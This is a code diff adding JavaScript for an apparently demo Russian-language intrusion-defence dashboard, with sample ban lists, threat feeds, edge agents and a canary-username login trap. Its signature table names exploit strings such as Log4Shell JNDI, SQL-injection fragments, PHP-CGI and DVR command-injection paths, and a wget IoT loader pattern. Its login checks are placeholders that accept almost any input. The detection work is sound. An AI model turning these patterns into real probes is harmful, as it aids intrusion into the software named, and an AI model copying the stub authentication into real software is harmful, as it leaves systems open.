+        { ip: '185.77.51.0/24',   country: 'LOG', type: 'CIDR /24', src: 'bot-net.ipset.txt', reason: 'Top botnet /24 (36 IPs — PMM traversal)', ttl: '72h 00m' },
+        { ip: '103.127.30.251',   country: 'LOG', type: 'IPv4',     src: 'bot-net.ipset.txt', reason: 'CVE-2026-142748 NemesIIS RCE (x38)', ttl: 'Permanent' },
+        { ip: '160.119.71.100',   country: 'LOG', type: 'IPv4',     src: 'bot-net.ipset.txt', reason: 'CVE-2024-3721 TBK DVR RCE (x178)', ttl: 'Permanent' },
+        { ip: '51.159.5.6',       country: 'LOG', type: 'IPv4',     src: 'bot-net.ipset.txt', reason: 'CVE-2024-4577 PHP-CGI RCE (x43)', ttl: 'Permanent' },
+        { ip: '103.82.120.207',   country: 'LOG', type: 'IPv4',     src: 'bot-net.ipset.txt', reason: 'CVE-2024-12847 Netgear syscmd', ttl: '24h 00m' },
+        { ip: '104.248.50.110',   country: 'LOG', type: 'IPv4',     src: 'bot-net.ipset.txt', reason: 'CVE-2021-24931 WP SCCP SQLi (x82)', ttl: '24h 00m' },
+        { ip: '101.43.144.102',   country: 'LOG', type: 'IPv4',     src: 'bot-net.ipset.txt', reason: 'GET /.git/config exposure (x161)', ttl: '24h 00m' },
+        { ip: '45.155.205.88',    country: 'NL',  type: 'IPv4',     src: 'Cluster (web-prod-1)', reason: 'CVE-2025-55182 React2Shell RSC', ttl: '59m 12s' },
+        { ip: '185.220.101.0/24', country: 'DE',  type: 'CIDR /24', src: 'Auto-Aggregation', reason: '14 attacking IPs in 60s (DPI + /.env)', ttl: 'Permanent' }
+      ],
+      feeds: [
+        { name: 'bot-net.ipset.txt (Real Log Import)', count: '50,804 IPs (74 WL skipped)', mode: 'TTL 72h Ban', updated: 'Только что', on: true },
+        { name: 'Spamhaus DROP / EDROP', count: '1,420 CIDRs', mode: 'Instant Ban', updated: '12 мин назад', on: true },
+        { name: 'FireHOL Level 1', count: '18,940 CIDRs', mode: 'Instant Ban', updated: '1 ч назад', on: true },
+        { name: 'Censys / Shodan Scanner ASNs', count: '640 CIDRs', mode: 'Audit', updated: '3 ч назад', on: false },
+        { name: 'Tor Exit Nodes', count: '1,180 IPs', mode: 'Strike (+1)', updated: '25 мин назад', on: false }
+      ],
+      signatures: [
+        { id: 'SIG-KEV-2023-34409', cve: 'CVE-2023-34409', proto: 'HTTP',     src: 'CISA KEV',  name: 'Percona PMM Path Traversal / Auth Bypass (38,260 hits)', pattern: 'simd: /graph/%2e%2e/ | /v1/management/', lane: 'Critical', mode: 'ban', kev: true },
+        { id: 'SIG-KEV-2026-142748',cve: 'CVE-2026-142748',proto: 'HTTP',     src: 'CISA KEV',  name: 'NemesIIS ASP.NET Cookieless RCE (80 hits)', pattern: 'simd: /(X(A))/ | %E2%80%A8 | End Sub', lane: 'Critical', mode: 'ban', kev: true },
+        { id: 'SIG-CRS-942100',     cve: 'CWE-89',         proto: 'HTTP',     src: 'OWASP CRS', name: 'SQLi Error/Time-Based (4,050 hits)', pattern: 'simd: EXTRACTVALUE | UNION SELECT | SLEEP(', lane: 'Critical', mode: 'ban', kev: false },
+        { id: 'SIG-KEV-2017-9841',  cve: 'CVE-2017-9841',  proto: 'HTTP',     src: 'CISA KEV',  name: 'PHPUnit eval-stdin.php RCE (195 hits)', pattern: 'path: /vendor/phpunit/.../eval-stdin.php', lane: 'Critical', mode: 'ban', kev: true },
+        { id: 'SIG-KEV-2024-4577',  cve: 'CVE-2024-4577',  proto: 'HTTP',     src: 'CISA KEV',  name: 'PHP-CGI Argument Injection (double-encoded %25AD)', pattern: 'query: allow_url_include | %25ad | -d+', lane: 'Critical', mode: 'ban', kev: true },
+        { id: 'SIG-KEV-2024-3721',  cve: 'CVE-2024-3721',  proto: 'HTTP',     src: 'CISA KEV',  name: 'TBK DVR Command Injection (x178 hits)', pattern: 'path: /device.rsp?opt=sys&cmd=___S_O_S_T_R_E_A_MAX___', lane: 'Critical', mode: 'ban', kev: true },
+        { id: 'SIG-KEV-2024-12847', cve: 'CVE-2024-12847', proto: 'HTTP',     src: 'Nuclei',    name: 'Netgear setup.cgi OS Cmd Injection (4 hits)', pattern: 'query: next_file=netgear.cfg & todo=syscmd', lane: 'Critical', mode: 'ban', kev: true },
+        { id: 'SIG-CVE-2021-24931', cve: 'CVE-2021-24931', proto: 'HTTP',     src: 'Nuclei',    name: 'WP SCCP Results Export SQLi (x82 hits)', pattern: 'query: action=ays_sccp_results_export_file', lane: 'Critical', mode: 'ban', kev: false },
+        { id: 'SIG-IOT-JAWS-01',    cve: 'EDB-41471',      proto: 'HTTP',     src: 'ET Open',   name: 'JAWS / Mozi IoT Loader RCE (12 hits)', pattern: 'path: /shell? | wget | Mozi.a | Mozi.m', lane: 'Critical', mode: 'ban', kev: false },
+        { id: 'SIG-BEH-FLASH-01',   cve: 'BIZ-LOGIC',      proto: 'BEHAVIOR', src: 'Built-in',  name: 'Flash-Call / OTP Pumping Abuse (2,751 hits)', pattern: 'path: /send_flash_call, /verify_flash_call/* | 422/500 burst', lane: 'Standard', mode: 'strike', kev: false },
+        { id: 'SIG-BEH-BRUTE-01',   cve: 'T1110',          proto: 'BEHAVIOR', src: 'Built-in',  name: 'Mobile Login & Admin Panel Brute (2,440 hits)', pattern: 'path: /login_by_mobile, /admin/main | 302/401/500', lane: 'Standard', mode: 'strike', kev: false },
+        { id: 'SIG-HTTP-BAK-01',    cve: 'CWE-530',        proto: 'HTTP',     src: 'OWASP CRS', name: 'PHP Backup / Source Leak (518 hits)', pattern: 'backup_ext: .php.bak, .php.inc, .php~ | /.git/config', lane: 'Standard', mode: 'ban', kev: false },
+        { id: 'SIG-HTTP-CONNECT',   cve: 'CWE-441',        proto: 'HTTP',     src: 'Built-in',  name: 'HTTP CONNECT Open-Proxy Probe (32 hits)', pattern: 'method: CONNECT | host:port', lane: 'Standard', mode: 'ban', kev: false },
+        { id: 'SIG-KEV-2025-55182', cve: 'CVE-2025-55182', proto: 'HTTP',     src: 'CISA KEV',  name: 'React2Shell / Next.js RSC Server Action', pattern: 'header: Next-Action | POST + Rsc', lane: 'Critical', mode: 'ban', kev: true },
+        { id: 'SIG-KEV-2021-44228', cve: 'CVE-2021-44228', proto: 'HTTP',     src: 'CISA KEV',  name: 'Log4Shell JNDI Injection', pattern: 'simd: ${jndi: | %24%7bjndi', lane: 'Critical', mode: 'ban', kev: true },
+        { id: 'SIG-ET-TLS-JA3-09',  cve: 'SCAN-JA3',       proto: 'TCP',      src: 'ET Open',   name: 'Nuclei / Masscan TLS ClientHello JA3', pattern: 'tls_ja3: e7d705a3286e19ea...', lane: 'Standard', mode: 'strike', kev: false },
+        { id: 'SIG-UDP-DPI-001',    cve: 'DPI-ACTIVE',     proto: 'UDP',      src: 'Built-in',  name: '148B Unobfuscated DPI / Censys Probe', pattern: 'len==148 && le32[0..4]==1', lane: 'Critical', mode: 'ban', kev: false },
+        { id: 'SIG-L4-SCAN-SYN',    cve: 'L4-RECON',       proto: 'L4',       src: 'Built-in',  name: 'TCP SYN / FIN / XMAS Port Scan', pattern: 'distinct_ports >= 10 in 10s', lane: 'Noise', mode: 'strike', kev: false }
+      ],
+      agents: [
+        { id: 'edge-eu-1', region: 'Frankfurt (DE)', ip: '10.0.0.1', status: 'Online', ping: '2ms', bundle: 'v2026.12.23-01', bans: 64, policy: 'Propagate All', collectors: ['NetFlow v5/v9', 'AF_PACKET', 'UDP Sensor', 'nftables O(1)'], revoked: false },
+        { id: 'edge-us-2', region: 'New York (US)', ip: '192.0.2.21', status: 'Online', ping: '38ms', bundle: 'v2026.12.23-01', bans: 41, policy: 'Propagate All', collectors: ['IPFIX :4739', 'TLS JA3/JA4', 'nftables O(1)', 'UDP DPI'], revoked: false },
+        { id: 'web-prod-1', region: 'Amsterdam (NL)', ip: '192.0.2.22', status: 'Online', ping: '11ms', bundle: 'v2026.12.23-01', bans: 89, policy: 'Critical Only', collectors: ['NetFlow v9', 'Nginx Mirror', '58+ Traps', 'Canary Auth'], revoked: false }
+      ]
+    };
+
+    // ==================== AUTH LOGIC ====================
+    document.querySelectorAll('[data-auth-tab]').forEach((btn) => {
+      btn.addEventListener('click', () => {
+        document.querySelectorAll('[data-auth-tab]').forEach((b) => b.classList.remove('active'));
+        btn.classList.add('active');
+        ['token', 'password', 'passkey'].forEach((t) => $('authTab-' + t).classList.toggle('hidden', t !== btn.dataset.authTab));
+        $('authAlert').className = 'auth-alert';
+      });
+    });
+
+    $('btnToggleTok').addEventListener('click', () => {
+      const i = $('loginToken');
+      i.type = i.type === 'password' ? 'text' : 'password';
+    });
+
+    function enterApp(user) {
+      $('activeUserName').textContent = user || 'secops';
+      $('authView').classList.add('hidden');
+      $('appView').classList.remove('hidden');
+      renderAll();
+      toast('Авторизация успешна — подключён к SSE потоку кластера');
+    }
+
+    $('btnLoginToken').addEventListener('click', () => {
+      if ($('loginToken').value.trim().length < 6) {
+        const a = $('authAlert');
+        a.className = 'auth-alert canary show';
+        a.textContent = 'Ошибка 401: укажите валидный Bearer Token (минимум 6 символов).';
+        return;
+      }
+      enterApp('token-admin');
+    });
+
+    function tryPasswordLogin(forcedUser) {
+      const u = (forcedUser ?? $('loginUser').value).trim().toLowerCase();
+      if (['root', 'admin_backup', 'support', 'test_vpn', 'superadmin_old'].includes(u)) {
+        const a = $('authAlert');
+        a.className = 'auth-alert canary show';
+        a.innerHTML = `<strong>🍯 CANARY HONEYTOKEN СРАБОТАЛ!</strong> Логин <code>${esc(u)}</code> — ловушка. В реальном режиме IP клиента был бы мгновенно добавлен в <code>@blocked_v4</code> и отправлен критический Telegram-алерт.`;
+        return;
+      }
+      enterApp(u || 'secops');
+    }
+
+    $('btnLoginPass').addEventListener('click', () => tryPasswordLogin());
+    $('btnTestCanary').addEventListener('click', () => { $('loginUser').value = 'root'; tryPasswordLogin('root'); });
+    $('btnLoginPasskey').addEventListener('click', () => {
+      const a = $('authAlert');
+      a.className = 'auth-alert ok show';
+      a.textContent = '✓ Touch ID / WebAuthn подтверждён — вход в Command Center...';
+      setTimeout(() => enterApp('anton (Passkey)'), 500);
+    });
+    $('btnQuickDemo').addEventListener('click', () => enterApp('secops'));
+    $('btnLogout').addEventListener('click', () => {
+      $('appView').classList.add('hidden');
+      $('authView').classList.remove('hidden');
+      $('authAlert').className = 'auth-alert';
+    });
+
+    // ==================== NAVIGATION ====================
+    const screenTitles = {
+      overview: 'Threat Command Overview',
+      terminal: 'Live Cluster Terminal & Forensic Stream',
+      ipsets: 'IP / CIDR Sets & Linux Firewall',
+      signatures: 'Exploit Signature DB & SIMD Playground',
+      cluster: 'Cluster Fleet & Edge Agents',
+      deception: 'Active Deception, Honeytokens & Alerts'
+    };
+
+    function goScreen(name) {
+      document.querySelectorAll('.nav-item').forEach((n) => n.classList.toggle('active', n.dataset.screen === name));
+      document.querySelectorAll('.screen').forEach((s) => s.classList.toggle('active', s.id === 'screen-' + name));
+      $('screenTitle').textContent = screenTitles[name] || name;
+    }
+
+    document.querySelectorAll('.nav-item').forEach((btn) => btn.addEventListener('click', () => goScreen(btn.dataset.screen)));
+    document.querySelectorAll('[data-goto]').forEach((btn) => btn.addEventListener('click', () => goScreen(btn.dataset.goto)));
+
+    // ==================== RENDER FUNCTIONS ====================
+    function cFlag(code) {
+      return (countryMeta[code] && countryMeta[code].flag) ? countryMeta[code].flag : '🌐';
+    }
+
+    function renderAll() {
+      renderKPIs();
+      renderLogBreakdown();
+      renderVipIncidents();
+      renderWorldGeoMap();
+      renderTerminal();
+      renderBans();
+      renderFeeds();
+      renderSignatures();
+      renderAgents();
+    }
+
+    function renderLogBreakdown() {
+      const el = $('logBreakdownGrid');
+      if (!el) return;
+      el.innerHTML = LOG_BREAKDOWN.map((item) => {
+        const col = item.sev === 'crit' ? 'var(--rose)' : (item.sev === 'high' ? 'var(--amber)' : (item.sev === 'teal' ? 'var(--teal)' : 'var(--sky)'));
+        const w = Math.max(4, Math.min(100, item.sev === 'crit' && item.pct < 1 ? 18 : item.pct));
+        return `
+          <div class="country-row" data-log-filter="${esc(item.key)}" title="Клик: фильтровать Live Terminal по «${esc(item.key)}»" style="padding:10px 12px;">
+            <div style="display:flex;justify-content:space-between;align-items:baseline;gap:8px;">
+              <strong style="font-size:12px;">${esc(item.label)}</strong>
+              <span class="mono" style="font-weight:800;font-size:12px;color:${col};">${item.count.toLocaleString('en-US')}</span>
+            </div>
+            <div class="mono dim" style="font-size:10.5px;margin-top:3px;white-space:nowrap;overflow:hidden;text-overflow:ellipsis;">${esc(item.note)}</div>
+            <div class="country-bar-bg"><div class="country-bar-fill" style="width:${w}%;background:${col};"></div></div>
+          </div>
+        `;
+      }).join('');
+      el.querySelectorAll('[data-log-filter]').forEach((card) => {
+        card.addEventListener('click', () => {
+          $('termSearch').value = card.dataset.logFilter;
+          goScreen('terminal');
+          renderTerminal();
+        });
+      });
+    }
+
+    function renderWorldGeoMap(burstCode) {
+      if (!$('worldLandLayer').innerHTML) initWorldMapBase();
+      const sorted = [...state.countries].sort((a, b) => b.probes - a.probes);
+      const maxP = Math.max(...sorted.map((c) => c.probes), 1);
+      $('geoFilterPill').textContent = countryFilter
+        ? `Страна: ${cFlag(countryFilter)} ${countryFilter}`
+        : 'Страна: Все';
+
+      const euPt = geoProj(8.68, 50.11);
+      const usPt = geoProj(-74.00, 40.71);
+      const hubs = { eu: { x: euPt[0], y: euPt[1] }, us: { x: usPt[0], y: usPt[1] } };
+      let arcsHtml = '';
+      let markersHtml = '';
+
+      sorted.forEach((c) => {
+        const meta = countryMeta[c.code];
+        if (!meta) return;
+        const [sx, sy] = geoProj(meta.lon, meta.lat);
+        const dst = hubs[meta.hub] || hubs.eu;
+        const mx = +((sx + dst.x) / 2).toFixed(1);
+        const dist = Math.hypot(sx - dst.x, sy - dst.y);
+        const my = +(Math.min(sy, dst.y) - Math.max(24, Math.min(105, dist * 0.28))).toFixed(1);
+        const col = c.policy === 'Geo-Block' ? '#a78bfa' : (c.sev === 'crit' ? '#fb7185' : (c.sev === 'high' ? '#f59e0b' : '#38bdf8'));
+        const isDim = countryFilter && countryFilter !== c.code;
+        const isBurst = burstCode === c.code;
+        const r = +(Math.max(5.0, Math.min(12, 4.5 + (c.probes / maxP) * 7.5))).toFixed(1);
+
+        arcsHtml += `<path class="geo-arc ${isDim ? 'dimmed' : ''} ${isBurst ? 'burst' : ''}" d="M${sx},${sy} Q${mx},${my} ${dst.x},${dst.y}" stroke="${col}" filter="url(#geoGlow)"/>`;
+        markersHtml += `
+          <g class="geo-marker" data-geo-code="${c.code}" opacity="${isDim ? 0.28 : 1}">
+            <circle cx="${sx}" cy="${sy}" r="${r + (isBurst ? 11 : 6)}" fill="none" stroke="${col}" stroke-width="${isBurst ? 2.4 : 1.2}" opacity="${isBurst ? 0.95 : 0.48}"/>
+            <circle class="core" cx="${sx}" cy="${sy}" r="${r}" fill="${col}" filter="url(#geoGlow)"/>
+            <text x="${sx}" y="${sy + r + 13}" text-anchor="middle" fill="#e2e8f0" font-size="10" font-weight="700" font-family="ui-monospace,monospace">${c.code}</text>
+          </g>
+        `;
+      });
+
+      $('worldArcsLayer').innerHTML = arcsHtml;
+      $('worldMarkersLayer').innerHTML = markersHtml;
+
+      $('countryList').innerHTML = sorted.map((c) => {
+        const meta = countryMeta[c.code] || { flag: '🌐', name: c.code, asn: '' };
+        const pct = Math.round((c.probes / maxP) * 100);
+        const activeCls = countryFilter === c.code ? 'active' : '';
+        const blockCls = c.policy === 'Geo-Block' ? 'geoblocked' : '';
+        return `
+          <div class="country-row ${activeCls} ${blockCls}" data-country-row="${c.code}">
+            <div style="display:flex;justify-content:space-between;align-items:center;gap:8px;">
+              <div style="display:flex;align-items:center;gap:8px;">
+                <span style="font-size:17px;">${meta.flag}</span>
+                <div>
+                  <div style="font-weight:700;font-size:12.5px;">${esc(meta.name)} <span class="mono muted">(${c.code})</span></div>
+                  <div class="mono dim" style="font-size:10.5px;">${c.probes.toLocaleString('en-US')} flows/m • ${c.mbps} Mbps • ${c.bans} bans</div>
+                  <div class="mono" style="font-size:10px;color:var(--sky);">${esc(meta.asn)} • ${esc(c.src)}</div>
+                </div>
+              </div>
+              <select class="input" data-geo-policy="${c.code}" style="padding:4px 7px;font-size:11px;" onclick="event.stopPropagation()">
+                ${['Monitor', 'Strict', 'Geo-Block'].map((p) => `<option ${p === c.policy ? 'selected' : ''}>${p}</option>`).join('')}
+              </select>
+            </div>
+            <div class="country-bar-bg"><div class="country-bar-fill" style="width:${pct}%;"></div></div>
+          </div>
+        `;
+      }).join('');
+
+      document.querySelectorAll('[data-geo-code]').forEach((el) => {
+        el.addEventListener('mouseenter', () => {
+          const code = el.dataset.geoCode;
+          const c = state.countries.find((x) => x.code === code);
+          const m = countryMeta[code];
+          if (c && m) {
+            $('geoHoverInfo').innerHTML = `<strong>${m.flag} ${esc(m.name)} (${code})</strong> • <span class="mono" style="color:var(--sky);">${esc(m.asn)}</span> • <span class="mono">${c.probes} flows/m (${c.mbps} Mbps)</span> • <span class="mono" style="color:var(--teal);">${esc(c.src)}</span>`;
+          }
+        });
+      });
+
+      document.querySelectorAll('[data-geo-code], [data-country-row]').forEach((el) => {
+        el.addEventListener('click', () => {
+          const code = el.dataset.geoCode || el.dataset.countryRow;
+          countryFilter = countryFilter === code ? null : code;
+          $('termCountry').value = countryFilter || '';
+          renderWorldGeoMap();
+          renderVipIncidents();
+          renderTerminal();
+        });
+      });
+
+      document.querySelectorAll('[data-geo-policy]').forEach((sel) => {
+        sel.addEventListener('change', () => {
+          const code = sel.dataset.geoPolicy;
+          const row = state.countries.find((x) => x.code === code);
+          if (row) {
+            row.policy = sel.value;
+            renderWorldGeoMap();
+            toast(`Geo-политика NetFlow для ${cFlag(code)} ${code} → ${row.policy}`);
+          }
+        });
+      });
+    }
+
+    function renderKPIs() {
+      const cidrs = state.bans.filter((b) => b.type.includes('CIDR')).length;
+      const totalBans = 50730 + state.bans.length; // 50,804 log IPs - 74 whitelisted + live bans
+      $('kpiBans').textContent = totalBans.toLocaleString('en-US');
+      $('kpiCidrSub').textContent = (10 + cidrs) + ' CIDR';
+      $('navBanCount').textContent = totalBans.toLocaleString('en-US');
+      $('kpiDrops').textContent = dropsCount.toLocaleString('en-US');
+      $('kpiVip').textContent = state.incidents.length;
+      $('navVipCount').textContent = state.incidents.length;
+      const online = state.agents.filter((a) => !a.revoked).length;
+      $('kpiNodes').textContent = `${online} / ${state.agents.length}`;
+      $('navAgentCount').textContent = `${online}/${state.agents.length}`;
+    }
+
+    function renderVipIncidents() {
+      let filtered = nodeFilter ? state.incidents.filter((i) => i.node === nodeFilter) : state.incidents;
+      if (countryFilter) filtered = filtered.filter((i) => i.country === countryFilter);
+      $('mapFilterHint').textContent = nodeFilter ? ('Фильтр: ' + nodeFilter) : 'Фильтр: Все ноды';
+      if (!filtered.length) {
+        $('vipList').innerHTML = '<div class="muted" style="text-align:center;padding:30px;">Нет критических инцидентов по текущему фильтру ноды/страны</div>';
+        return;
+      }
+      $('vipList').innerHTML = filtered.map((inc) => `
+        <div class="inc-item" data-inc-id="${esc(inc.id)}">
+          <div class="inc-top">
+            <div style="display:flex;gap:6px;align-items:center;flex-wrap:wrap;">
+              <span class="badge b-crit">${esc(inc.sev)}</span>
+              ${inc.kev ? '<span class="badge b-kev">CISA KEV</span>' : ''}
+              ${inc.smokescreen ? '<span class="badge b-high">SMOKESCREEN</span>' : ''}
+              <span class="badge b-med">${esc(inc.proto)}</span>
+              ${inc.country ? `<span class="badge b-low">${cFlag(inc.country)} ${esc(inc.country)}</span>` : ''}
+            </div>
+            <span class="mono muted" style="font-size:11px;">${esc(inc.time)} • ${esc(inc.node)}</span>
+          </div>
+          <div style="font-weight:700;margin-bottom:2px;">${esc(inc.title)}</div>
+          <div class="mono muted" style="font-size:11.5px;">${esc(inc.ip)} → ${esc(inc.target)} • ${esc(inc.cve)}</div>
+        </div>
+      `).join('');
+
+      document.querySelectorAll('[data-inc-id]').forEach((el) => {
+        el.addEventListener('click', () => {
+          const item = state.incidents.find((x) => x.id === el.dataset.incId);
+          if (item) openForensic(item);
+        });
+      });
+    }
+
+    function renderTerminal() {
+      const q = ($('termSearch').value || '').trim().toLowerCase();
+      const fp = $('termProto').value;
+      const fn = $('termNode').value;
+      const fc = $('termCountry').value;
+      const list = state.logs.filter((l) => {
+        if (fp && l.proto !== fp) return false;
+        if (fn && l.node !== fn) return false;
+        if (fc && l.country !== fc) return false;
+        if (q && !(l.ip + ' ' + l.msg + ' ' + l.node + ' ' + l.tag + ' ' + (l.country || '')).toLowerCase().includes(q)) return false;
+        return true;
+      });
+      $('termBody').innerHTML = list.map((l) => {
+        const badgeCls = l.tag === 'CRIT' ? 'b-crit' : (l.tag === 'WARN' ? 'b-high' : (l.tag === 'NFT' || l.tag === 'SIMD' || l.tag === 'WL' ? 'b-teal' : 'b-med'));
+        const cTag = l.country ? `${cFlag(l.country)} ${l.country} ` : '';
+        return `
+          <div class="term-line ${l.cls}" data-log-id="${esc(l.id)}">
+            <span class="dim">${esc(l.time)}</span>
+            <span><span class="badge ${badgeCls}">${esc(l.tag)}</span></span>
+            <span class="tl-node" style="color:var(--sky);">${esc(l.node)}</span>
+            <span class="tl-ip" style="color:${l.tag === 'CRIT' ? '#fda4af' : '#cbd5e1'};">${cTag}${esc(l.ip)}</span>
+            <span>${esc(l.msg)}</span>
+          </div>
+        `;
+      }).join('');
+
+      document.querySelectorAll('[data-log-id]').forEach((row) => {
+        row.addEventListener('click', () => {
+          const found = state.incidents.find((x) => x.id === row.dataset.logId);
+          if (found) {
+            openForensic(found);
+          } else {
+            const log = state.logs.find((x) => x.id === row.dataset.logId);
+            if (log) {
+              openForensic({
+                id: log.id, time: log.time, node: log.node, proto: log.proto, sev: log.tag,
+                ip: log.ip, sigId: 'SIG-AUTO-' + log.proto, cve: log.proto + '-EVENT', kev: false, epss: '—', mitre: 'T1595',
+                smokescreen: underAttack, title: log.msg, target: log.proto + ' stream',
+                matchedPart: log.msg, raw: `[${log.time}] [${log.node}] ${log.ip} :: ${log.msg}`,
+                action: 'logged + nftables_checked'
+              });
+            }
+          }
+        });
+      });
+    }
+
+    function renderBans() {
+      const q = ($('banSearch').value || '').trim().toLowerCase();
+      const rows = state.bans.filter((b) => !q || (b.ip + ' ' + b.reason + ' ' + b.src).toLowerCase().includes(q));
+      $('banTableCount').textContent = rows.length;
+      $('banTableBody').innerHTML = rows.map((b) => `
+        <tr>
+          <td class="mono" style="font-weight:700;color:var(--rose);">${esc(b.ip)}</td>
+          <td class="mono">${b.country ? `${cFlag(b.country)} ${esc(b.country)}` : '—'}</td>
+          <td><span class="badge ${b.type.includes('CIDR') ? 'b-viol' : 'b-low'}">${esc(b.type)}</span></td>
+          <td class="muted">${esc(b.src)}</td>
+          <td>${esc(b.reason)}</td>
+          <td class="mono muted">${esc(b.ttl)}</td>
+          <td><button class="btn xs" data-unban="${esc(b.ip)}">Разбанить</button></td>
+        </tr>
+      `).join('');
+      document.querySelectorAll('[data-unban]').forEach((btn) => {
+        btn.addEventListener('click', () => {
+          state.bans = state.bans.filter((x) => x.ip !== btn.dataset.unban);
+          renderBans(); renderKPIs();
+          toast('Удалено из @blocked_v4 на всём кластере: ' + btn.dataset.unban);
+        });
+      });
+    }
+
+    function renderFeeds() {
+      $('feedsTableBody').innerHTML = state.feeds.map((f, idx) => `
+        <tr>
+          <td><input type="checkbox" ${f.on ? 'checked' : ''} data-feed-idx="${idx}" style="accent-color:var(--teal);width:16px;height:16px;cursor:pointer;" /></td>
+          <td><strong>${esc(f.name)}</strong></td>
+          <td class="mono" style="color:var(--sky);">${esc(f.count)}</td>
+          <td><span class="badge ${f.mode === 'Instant Ban' ? 'b-crit' : 'b-med'}">${esc(f.mode)}</span></td>
+          <td class="muted">${esc(f.updated)}</td>
+        </tr>
+      `).join('');
+      document.querySelectorAll('[data-feed-idx]').forEach((cb) => {
+        cb.addEventListener('change', () => {
+          const f = state.feeds[+cb.dataset.feedIdx];
+          f.on = cb.checked;
+          toast(`${f.name}: ${f.on ? 'включён в @blocked_v4' : 'отключён'}`);
+        });
+      });
+    }
+
+    function renderSignatures() {
+      const q = ($('sigSearch').value || '').trim().toLowerCase();
+      const fs = $('sigSource').value;
+      const fp = $('sigProto').value;
+      const list = state.signatures.filter((s) => {
+        if (fs && s.src !== fs) return false;
+        if (fp && s.proto !== fp) return false;
+        if (q && !(s.id + ' ' + s.cve + ' ' + s.name + ' ' + s.pattern).toLowerCase().includes(q)) return false;
+        return true;
+      });
+      $('sigTableBody').innerHTML = list.map((s) => `
+        <tr>
+          <td>
+            <div class="mono" style="font-weight:700;color:var(--sky);">${esc(s.id)}</div>
+            <div style="margin-top:3px;display:flex;gap:5px;">
+              <span class="badge b-low">${esc(s.cve)}</span>
+              ${s.kev ? '<span class="badge b-kev">KEV</span>' : ''}
+            </div>
+          </td>
+          <td><span class="badge b-teal">${esc(s.proto)}</span></td>
+          <td class="muted">${esc(s.src)}</td>
+          <td>
+            <div style="font-weight:600;">${esc(s.name)}</div>
+            <div class="mono dim" style="font-size:11px;">${esc(s.pattern)}</div>
+          </td>
+          <td><span class="badge ${s.lane === 'Critical' ? 'b-crit' : (s.lane === 'Standard' ? 'b-med' : 'b-low')}">${esc(s.lane)}</span></td>
+          <td>
+            <div class="seg" data-sig-mode="${esc(s.id)}">
+              <button class="${s.mode === 'ban' ? 'active m-ban' : ''}" data-m="ban">Ban</button>
+              <button class="${s.mode === 'strike' ? 'active m-strike' : ''}" data-m="strike">Strike</button>
+              <button class="${s.mode === 'audit' ? 'active m-audit' : ''}" data-m="audit">Audit</button>
+              <button class="${s.mode === 'off' ? 'active m-off' : ''}" data-m="off">Off</button>
+            </div>
+          </td>
+        </tr>
+      `).join('');
+
+      document.querySelectorAll('[data-sig-mode] button').forEach((btn) => {
+        btn.addEventListener('click', () => {
+          const id = btn.parentElement.dataset.sigMode;
+          const sig = state.signatures.find((x) => x.id === id);
+          if (sig) {
+            sig.mode = btn.dataset.m;
+            renderSignatures();
+            toast(`Сигнатура ${id} переведена в режим: ${sig.mode.toUpperCase()} (Hot-Reload)`);
+          }
+        });
+      });
+    }
+
+    function renderAgents() {
+      $('agentGrid').innerHTML = state.agents.map((a, idx) => `
+        <div class="agent-card ${a.revoked ? 'revoked' : ''}">
+          <div style="display:flex;justify-content:space-between;align-items:flex-start;">
+            <div>
+              <div style="display:flex;align-items:center;gap:8px;">
+                <span class="dot ${a.revoked ? 'rose' : 'teal'}"></span>
+                <strong class="mono" style="font-size:15px;">${esc(a.id)}</strong>
+              </div>
+              <div class="muted" style="font-size:12px;margin-top:2px;">${esc(a.region)} • <span class="mono">${esc(a.ip)}</span></div>
+            </div>
+            <span class="badge ${a.revoked ? 'b-crit' : 'b-teal'}">${a.revoked ? 'REVOKED' : ('ONLINE ' + a.ping)}</span>
+          </div>
+          <div class="collector-tags">
+            ${a.collectors.map((c) => `<span class="badge b-med">${esc(c)}</span>`).join('')}
+          </div>
+          <div style="display:flex;justify-content:space-between;font-size:12px;" class="muted">
+            <span>Bundle: <span class="mono" style="color:var(--text);">${esc(a.bundle)}</span></span>
+            <span>Локальных банов: <strong class="mono" style="color:var(--rose);">${a.bans}</strong></span>
+          </div>
+          <div style="display:flex;gap:8px;align-items:center;">
+            <select data-agent-policy="${idx}" style="flex:1;padding:6px 9px;font-size:12px;">
+              ${['Propagate All', 'Critical Only', 'Local Only'].map((p) => `<option ${p === a.policy ? 'selected' : ''}>${p}</option>`).join('')}
+            </select>
+            <button class="btn xs ${a.revoked ? 'primary' : 'danger'}" data-agent-revoke="${idx}">${a.revoked ? 'Восстановить' : 'Revoke'}</button>
+          </div>
+        </div>
+      `).join('');
+
+      document.querySelectorAll('[data-agent-policy]').forEach((sel) => {
+        sel.addEventListener('change', () => {
+          const a = state.agents[+sel.dataset.agentPolicy];
+          a.policy = sel.value;
+          toast(`Агент ${a.id}: политика обновлена → ${a.policy}`);
+        });
+      });
+      document.querySelectorAll('[data-agent-revoke]').forEach((btn) => {
+        btn.addEventListener('click', () => {
+          const a = state.agents[+btn.dataset.agentRevoke];
+          a.revoked = !a.revoked;
+          renderAgents(); renderKPIs();
+          toast(a.revoked ? `Токен агента ${a.id} отозван (Anti-Poisoning)` : `Агент ${a.id} снова подключён к кластеру`);
+        });
+      });
+    }
+
+    // ==================== FORENSIC DRAWER ====================
+    function openForensic(inc) {
+      activeForensic = inc;
+      $('drId').textContent = `${inc.id} • ${inc.node} • ${inc.time}`;
+      $('drawerBody').innerHTML = `
+        <div style="display:flex;gap:6px;flex-wrap:wrap;">
+          <span class="badge b-crit">${esc(inc.sev)}</span>
+          ${inc.kev ? '<span class="badge b-kev">CISA KEV</span>' : ''}
+          ${inc.smokescreen ? '<span class="badge b-high">SMOKESCREEN SUSPECT</span>' : ''}
+          <span class="badge b-teal">${esc(inc.proto)}</span>
+          <span class="badge b-low">${esc(inc.mitre)}</span>
+        </div>
+        <div>
+          <div style="font-size:16px;font-weight:800;margin-bottom:4px;">${esc(inc.title)}</div>
+          <div class="mono muted" style="font-size:12px;">Source: <strong style="color:var(--rose);">${esc(inc.ip)}</strong> (${cFlag(inc.country || 'LOG')} ${esc(inc.country || 'LOG')}) → Target: <strong style="color:var(--sky);">${esc(inc.target)}</strong></div>
+        </div>
+        <div style="display:grid;grid-template-columns:1fr 1fr;gap:8px;">
+          <div class="auth-metric"><div class="m-lbl">Signature ID</div><div class="mono" style="font-weight:700;color:var(--sky);margin-top:3px;">${esc(inc.sigId)}</div></div>
